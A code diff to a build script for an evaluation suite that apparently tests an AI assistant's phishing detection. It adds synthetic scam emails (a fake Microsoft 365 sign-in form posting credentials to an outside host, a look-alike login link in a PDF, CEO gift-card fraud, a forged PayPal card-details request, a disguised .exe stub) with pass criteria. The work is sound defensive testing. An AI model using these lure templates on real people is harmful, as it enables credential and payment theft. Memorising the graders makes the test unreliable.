@@ -30,6 +30,12 @@ set -eu
 for f in "$(dirname "$0")"/sample.*; do cp "$f" .; done
 """
 
+SETUP_GENERATED = """#!/usr/bin/env bash
+# Generate this case's sample email in the agent's working directory.
+set -eu
+python3 "$(dirname "$0")/../build_cases.py" --sample {case} --out "$PWD"
+"""
+
 RECEIVED_GMAIL = (
     "Received: from mail.sender.example (mail.sender.example. [192.0.2.10])\n"
     "        by mx.google.com with ESMTPS id x1si123;\n"
@@ -290,6 +296,75 @@ def genuine_heavy_marketing() -> bytes:
         "dmarc=pass (p=REJECT sp=REJECT dis=NONE) header.from=email.airnewzealand.co.nz"])
 
 
+def pdf_link_attachment() -> bytes:
+    pdf = (b"%PDF-1.4\n1 0 obj << /Type /Annot /Subtype /Link /Rect [100 600 300 640] "
+           b"/A << /S /URI /URI (https://micros0ft-login.top/auth/salary) >> >> endobj\n"
+           b"2 0 obj << /Type /Page >> endobj\n%%EOF\n")
+    raw = _message([("From", "HR Team <hr@fabrikam-hr.example>"), ("To", "you@example.org"),
+                    ("Subject", "Salary review 2027 - confidential"), ("Date", "Thu, 17 Dec 2026 08:59:40 +0000")],
+                   text="Hi,\n\nPlease review the attached salary adjustment letter and sign by Friday.\n\nHR",
+                   attachments=[("Salary_Review_2027.pdf", pdf, "application/pdf")])
+    return _raw_with_received(raw, received=_received("mail.fabrikam-hr.example", "192.0.2.77"), auth_lines=[
+        "Authentication-Results: mx.google.com; spf=pass smtp.mailfrom=hr@fabrikam-hr.example; "
+        "dkim=pass header.i=@fabrikam-hr.example; dmarc=pass header.from=fabrikam-hr.example"])
+
+
+def html_login_attachment() -> bytes:
+    page = ("<html><head><title>Microsoft 365</title></head><body style='font-family:Segoe UI'>"
+            "<h2>Sign in to view your document</h2><p>Your session expired. Sign in to open "
+            "Remittance_Advice.pdf.</p><form action='https://remit-viewer.pages.dev/submit' method='post'>"
+            "<input name='email' placeholder='Email'><input type='password' name='pw' placeholder='Password'>"
+            "<button>Sign in</button></form></body></html>").encode()
+    raw = _message([("From", "Accounts <accounts@harbour-freight-nz.example>"), ("To", "you@example.org"),
+                    ("Subject", "Remittance advice"), ("Date", "Thu, 17 Dec 2026 08:59:30 +0000")],
+                   text="Hello,\n\nPlease find the remittance advice attached.\n\nAccounts",
+                   attachments=[("Remittance_Advice.html", page, "text/html")])
+    return _raw_with_received(raw, received=_received("smtp.harbour-freight-nz.example", "192.0.2.80"), auth_lines=[
+        "Authentication-Results: mx.google.com; spf=pass smtp.mailfrom=accounts@harbour-freight-nz.example; "
+        "dkim=none; dmarc=none header.from=harbour-freight-nz.example"])
+
+
+def ceo_gift_cards() -> bytes:
+    raw = _message([("From", "Sarah Chen (CEO) <sarah.chen.office@gmail.com>"), ("To", "pat@contoso.co.nz"),
+                    ("Subject", "Quick task"), ("Date", "Thu, 17 Dec 2026 08:59:20 +0000")],
+                   text="Pat, are you at your desk? I need you to buy six Apple gift cards ($200 each) for a "
+                        "client thank-you today. Scratch the backs and send me photos of the codes. Keep this "
+                        "between us for now, it's a surprise.\n\nSarah\nSent from my iPhone", cte="7bit")
+    return _raw_with_received(raw, received=_received("mail-sor-f41.google.com", "209.85.220.41"), auth_lines=[
+        "Authentication-Results: mx.google.com; spf=pass smtp.mailfrom=sarah.chen.office@gmail.com; "
+        "dkim=pass header.i=@gmail.com; dmarc=pass (p=NONE sp=QUARANTINE dis=NONE) header.from=gmail.com"])
+
+
+def forged_auth_pair() -> bytes:
+    # Pasted source with a forged Received *and* a forged pass: nothing proves either is real.
+    return (b"Received: from relay.example by mx.attacker-mail.example with ESMTP; Thu, 17 Dec 2026 08:59:00 +0000\n"
+            b"Authentication-Results: mx.attacker-mail.example; spf=pass smtp.mailfrom=paypal.com; "
+            b"dkim=pass header.d=paypal.com; dmarc=pass header.from=paypal.com\n"
+            b"From: PayPal <service@paypal.com>\nTo: you@example.org\nSubject: Account limited - verify now\n"
+            b"Date: Thu, 17 Dec 2026 08:58:00 +0000\nMIME-Version: 1.0\nContent-Type: text/plain; charset=utf-8\n\n"
+            b"We've limited your account. To restore access, reply with your full card number, expiry "
+            b"date and CVV within 24 hours.\n\nPayPal Security\n")
+
+
+def nested_zip_program() -> bytes:
+    import io
+    import zipfile
+
+    inner = io.BytesIO()
+    with zipfile.ZipFile(inner, "w") as z:
+        z.writestr(zipfile.ZipInfo("Statement_December.pdf.exe", date_time=(2026, 12, 17, 9, 0, 0)), b"MZ\x90\x00" + b"\x00" * 200)
+    outer = io.BytesIO()
+    with zipfile.ZipFile(outer, "w") as z:
+        z.writestr(zipfile.ZipInfo("statements.zip", date_time=(2026, 12, 17, 9, 0, 0)), inner.getvalue())
+    raw = _message([("From", "Billing <billing@harboursupplies.example>"), ("To", "you@example.org"),
+                    ("Subject", "December statement"), ("Date", "Thu, 17 Dec 2026 08:59:10 +0000")],
+                   text="Hi,\n\nYour December statement is attached.\n\nBilling",
+                   attachments=[("Statement.zip", outer.getvalue(), "application/zip")])
+    return _raw_with_received(raw, received=_received("mail.harboursupplies.example", "192.0.2.25"), auth_lines=[
+        "Authentication-Results: mx.google.com; spf=pass smtp.mailfrom=billing@harboursupplies.example; "
+        "dkim=pass header.i=@harboursupplies.example; dmarc=pass header.from=harboursupplies.example"])
+
+
 def _json(obj) -> str:
     import json
 
@@ -389,7 +464,13 @@ def case(name, prompt, graders, tags, sample=None, runs=2, max_turns=16, mocks=N
         shutil.rmtree(d)
     (d / "graders").mkdir(parents=True)
     yaml = f'schema_version: "1.1"\nname: {name}\n'
-    if sample:
+    if sample == "generated":
+        # Binary or malware-like samples aren't committed (they'd ship inside the installed
+        # plugin): setup.sh generates them when the eval runs.
+        (d / "setup.sh").write_text(SETUP_GENERATED.format(case=name))
+        (d / "setup.sh").chmod(0o755)
+        yaml += "context:\n  scaffold_script: setup.sh\n"
+    elif sample:
         filename, data = sample
         (d / filename).write_bytes(data)
         (d / "setup.sh").write_text(SETUP)
@@ -496,7 +577,7 @@ def build() -> None:
              Pass only if the answer identifies that the sender (paypa1-secure.com) or the link
              destination (paypal.com.account-verify.xyz) is not PayPal's. An answer that says it
              couldn't read the file, or gives only generic advice, fails.""")},
-         ["scam", "outlook-msg"], ("sample.msg", outlook_msg_sample()))
+         ["scam", "outlook-msg"], "generated")
 
     case("pasted-shell-trap", PASTED_SHELL_TRAP,
          {"verdict": SCAM, "uses-skill": SKILL_FIRED, "no-heredoc": NO_HEREDOC,
@@ -555,7 +636,7 @@ def build_hard() -> None:
              The attached zip contains Invoice_December.pdf.exe, a program disguised as a PDF.
              Pass only if the answer says the zip contains a program or .exe file (disguised as a
              PDF). Saying only that zip files can be risky, without finding the .exe, fails."""),
-         ["scam", "hard", "attachment"], ("sample.eml", zip_hidden_program()))
+         ["scam", "hard", "attachment"], "generated")
 
     case("hard-genuine-security-alert",
          "I got this 'unusual sign-in' email from Microsoft (sample.eml). Is it phishing?",
@@ -569,6 +650,52 @@ def build_hard() -> None:
          "This Air New Zealand email (sample.eml) has loads of tracking links and some hidden text. "
          "Is it a scam?",
          GENUINE_GRADERS, ["genuine", "hard"], ("sample.eml", genuine_heavy_marketing()))
+
+    case("hard-pdf-link-attachment",
+         "HR sent me my salary review (sample.eml). Should I open the PDF and sign it?",
+         scam("""
+             The attached PDF's link goes to micros0ft-login.top, a look-alike of Microsoft with
+             a zero for the "o". Pass only if the answer says the PDF contains a link to a fake
+             or look-alike site. Generic caution about attachments, without finding the link,
+             fails."""),
+         ["scam", "hard", "attachment"], ("sample.eml", pdf_link_attachment()))
+
+    case("hard-html-login-attachment",
+         "A supplier sent a remittance advice (sample.eml). It opens in my browser and asks me to sign in to "
+         "Microsoft to see it. Is that normal?",
+         scam("""
+             The attachment is an HTML page with a password form that submits to
+             remit-viewer.pages.dev. Pass only if the answer says the attachment is a fake
+             sign-in page (or that it sends what you type to another site) and tells the user
+             not to enter their password."""),
+         ["scam", "hard", "attachment"], ("sample.eml", html_login_attachment()))
+
+    case("hard-ceo-gift-cards",
+         "I'm Pat at Contoso. Our CEO Sarah just emailed me (sample.eml) asking for gift cards. I should just do it, right?",
+         scam("""
+             The "CEO" writes from a Gmail address and asks for gift cards in secret: classic CEO
+             fraud. Pass only if the answer says not to buy the cards and to confirm with Sarah
+             through a known channel (phone, in person), and points out the Gmail address or the
+             gift-card request as the warning signs."""),
+         ["scam", "hard", "bec"], ("sample.eml", ceo_gift_cards()))
+
+    case("hard-forged-auth-pair",
+         "I pasted this PayPal email's full source into sample.eml. The headers say SPF, DKIM and DMARC all "
+         "passed, so it's genuine, isn't it? They want my card details.",
+         scam("""
+             The authentication results were written by an unknown server (mx.attacker-mail.example)
+             and could be forged along with the Received header above them. Pass only if the
+             answer does not treat the passes as proof, and tells the user not to send card
+             details (PayPal never asks for these by email)."""),
+         ["scam", "hard", "forged-headers", "pressure"], ("sample.eml", forged_auth_pair()))
+
+    case("hard-nested-zip-program",
+         "Our supplier sent their December statement as a zip (sample.eml). OK to open it?",
+         scam("""
+             The zip contains another zip, which contains Statement_December.pdf.exe: a program
+             disguised as a PDF. Pass only if the answer says the attachment contains a program
+             or .exe file. Saying only that zip files can be risky fails."""),
+         ["scam", "hard", "attachment"], "generated")
 
     case("connector-gmail-bank-change",
          "I'm Pat in accounts at Contoso. Is the latest email in my Gmail inbox OK? It's asking me to "
@@ -586,7 +713,18 @@ def build_hard() -> None:
          ["genuine", "connector", "outlook"], mocks=outlook_mocks())
 
 
+GENERATED_SAMPLES = {
+    "hard-nested-zip-program": ("sample.eml", lambda: nested_zip_program()),
+    "outlook-msg-file": ("sample.msg", lambda: outlook_msg_sample()),
+    "hard-zip-hidden-program": ("sample.eml", lambda: zip_hidden_program()),
+}
+
+
 if __name__ == "__main__":
+    if len(sys.argv) == 5 and sys.argv[1] == "--sample" and sys.argv[3] == "--out":
+        filename, make = GENERATED_SAMPLES[sys.argv[2]]
+        (Path(sys.argv[4]) / filename).write_bytes(make())
+        sys.exit(0)
     build()
     build_hard()
     print("cases:", ", ".join(sorted(p.name for p in EVALS.iterdir() if (p / "prompt.md").exists())))
